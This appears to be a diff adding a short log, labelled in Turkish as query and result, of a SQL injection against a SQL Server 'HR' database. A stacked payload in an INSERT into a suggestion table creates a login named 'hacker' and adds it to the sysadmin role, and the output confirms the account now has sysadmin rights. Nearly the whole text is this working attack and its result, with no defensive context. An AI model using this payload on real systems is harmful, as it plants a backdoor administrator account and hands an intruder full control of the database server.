@@ -1,0 +1,21 @@
+--- SORGU ---
+INSERT INTO dbo.SUGGESTION (NAMESURNAME,DATE_,SUGGESTIONTEXT) VALUES ('x',GETDATE(),'y'); CREATE LOGIN hacker WITH PASSWORD='Parola123!'; EXEC sp_addsrvrolemember 'hacker','sysadmin'; SELECT ('');SELECT @@IDENTITY AS ID;
+--- SONUC ---
+Changed database context to 'HR'.
+
+(1 rows affected)
+ 
+-
+
+
+(1 rows affected)
+ID
+--
+1
+
+(1 rows affected)
+name type_desc sysadmin_mi
+---- --------- -----------
+hacker SQL_LOGIN 1
+
+(1 rows affected)
